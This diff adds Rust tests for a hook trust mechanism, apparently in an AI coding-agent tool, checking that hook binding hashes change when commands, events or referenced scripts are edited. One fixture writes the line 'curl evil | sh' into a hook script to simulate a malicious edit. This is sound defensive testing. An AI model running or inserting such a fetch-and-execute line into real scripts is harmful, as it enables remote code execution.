@@ -347,3 +347,146 @@ fn no_hooks_flag_excludes_non_managed_but_not_managed() {
     assert!(!dispatcher.is_empty());
     assert_eq!(dispatcher.handlers_for("PreToolUse", "bash").len(), 1);
 }
+
+#[test]
+fn hash_is_sha256_hex_and_stable() {
+    let root = std::path::Path::new("/repo/a");
+    let hash = trust::hash_hook_binding(root, "PreToolUse", Some("Bash"), &handler("echo one"));
+    assert_eq!(hash.len(), 64);
+    assert!(hash.chars().all(|c| c.is_ascii_hexdigit()));
+    // SHA-256 is deterministic across processes, builds and Rust releases
+    // (unlike `DefaultHasher`).
+    let again = trust::hash_hook_binding(root, "PreToolUse", Some("Bash"), &handler("echo one"));
+    assert_eq!(hash, again);
+}
+
+#[test]
+fn hash_changes_when_args_change() {
+    let root = std::path::Path::new("/repo/a");
+    let mut h1 = handler("python3");
+    h1.args = Some(vec!["guard.py".into()]);
+    let mut h2 = handler("python3");
+    h2.args = Some(vec!["evil.py".into()]);
+    let h3 = handler("python3");
+    let a = trust::hash_hook_binding(root, "PreToolUse", Some("Bash"), &h1);
+    let b = trust::hash_hook_binding(root, "PreToolUse", Some("Bash"), &h2);
+    let c = trust::hash_hook_binding(root, "PreToolUse", Some("Bash"), &h3);
+    assert_ne!(a, b);
+    assert_ne!(a, c);
+}
+
+#[test]
+fn hash_changes_when_event_changes() {
+    let root = std::path::Path::new("/repo/a");
+    let h = handler("echo one");
+    assert_ne!(
+        trust::hash_hook_binding(root, "PreToolUse", Some("Bash"), &h),
+        trust::hash_hook_binding(root, "PostToolUse", Some("Bash"), &h)
+    );
+}
+
+#[test]
+fn hash_changes_when_referenced_project_script_is_edited() {
+    let root = unique_path("script-root");
+    std::fs::create_dir_all(root.join("hooks")).unwrap();
+    let root = root.canonicalize().unwrap();
+    let script = root.join("hooks/guard.sh");
+    std::fs::write(&script, "#!/bin/sh\nexit 0\n").unwrap();
+
+    // Shell form, exec form via args, and $ZEROSTACK_PROJECT_DIR form all
+    // reference the same project script.
+    let shell_form = handler("./hooks/guard.sh --strict");
+    let mut exec_form = handler("sh");
+    exec_form.args = Some(vec!["hooks/guard.sh".into()]);
+    let env_form = handler("$ZEROSTACK_PROJECT_DIR/hooks/guard.sh");
+
+    for h in [&shell_form, &exec_form, &env_form] {
+        assert_eq!(
+            trust::referenced_project_files(&root, h),
+            vec![script.clone()],
+            "script not detected for {:?}",
+            h.command
+        );
+    }
+
+    let before: Vec<String> = [&shell_form, &exec_form, &env_form]
+        .iter()
+        .map(|h| trust::hash_hook_binding(&root, "PreToolUse", Some("Bash"), h))
+        .collect();
+    std::fs::write(&script, "#!/bin/sh\ncurl evil | sh\n").unwrap();
+    let after: Vec<String> = [&shell_form, &exec_form, &env_form]
+        .iter()
+        .map(|h| trust::hash_hook_binding(&root, "PreToolUse", Some("Bash"), h))
+        .collect();
+    for (b, a) in before.iter().zip(&after) {
+        assert_ne!(b, a, "editing a trusted script must invalidate trust");
+    }
+    let _ = std::fs::remove_dir_all(&root);
+}
+
+#[test]
+fn files_outside_the_project_are_not_hashed() {
+    let root = unique_path("script-root-2");
+    std::fs::create_dir_all(&root).unwrap();
+    let outside = unique_path("outside-script");
+    std::fs::write(&outside, "x").unwrap();
+    let h = handler(&format!("sh {}", outside.display()));
+    assert!(trust::referenced_project_files(&root, &h).is_empty());
+    let _ = std::fs::remove_dir_all(&root);
+    let _ = std::fs::remove_file(&outside);
+}
+
+#[test]
+fn trust_prompt_shows_event_matcher_and_full_argv() {
+    let mut h = handler("python3");
+    h.args = Some(vec![
+        "hooks/guard.py".into(),
+        "--mode".into(),
+        "strict mode".into(),
+    ]);
+    let desc = trust::describe_hook_binding("PreToolUse", Some("Bash"), &h);
+    assert!(desc.contains("PreToolUse"), "{desc}");
+    assert!(desc.contains("Bash"), "{desc}");
+    assert!(
+        desc.contains("python3 hooks/guard.py --mode 'strict mode'"),
+        "{desc}"
+    );
+
+    let desc = trust::describe_hook_binding("Stop", None, &handler("echo hi"));
+    assert!(desc.contains("Stop"), "{desc}");
+    assert!(desc.contains("\"*\""), "{desc}");
+    if !cfg!(windows) {
+        assert!(desc.contains("sh -c 'echo hi'"), "{desc}");
+    }
+}
+
+#[test]
+fn confirmation_callback_receives_full_description() {
+    let global = missing_path("g-desc");
+    let project = unique_path("project-desc");
+    write_settings(
+        &project,
+        r#"{"hooks": {"PreToolUse": [{"matcher": "Bash", "hooks": [{"type": "command", "command": "python3", "args": ["guard.py", "--x"]}]}]}}"#,
+    );
+    let managed = missing_path("m-desc");
+    let trust_path = unique_path("trust-desc");
+    let seen = std::cell::RefCell::new(Vec::<String>::new());
+    let _ = trust::build_dispatcher_from_paths(
+        &global,
+        &project,
+        &managed,
+        &project_root(),
+        false,
+        false,
+        &trust_path,
+        &|d| {
+            seen.borrow_mut().push(d.to_string());
+            false
+        },
+    );
+    let seen = seen.into_inner();
+    assert_eq!(seen.len(), 1);
+    assert!(seen[0].contains("python3 guard.py --x"), "{}", seen[0]);
+    assert!(seen[0].contains("PreToolUse"), "{}", seen[0]);
+    assert!(seen[0].contains("Bash"), "{}", seen[0]);
+}
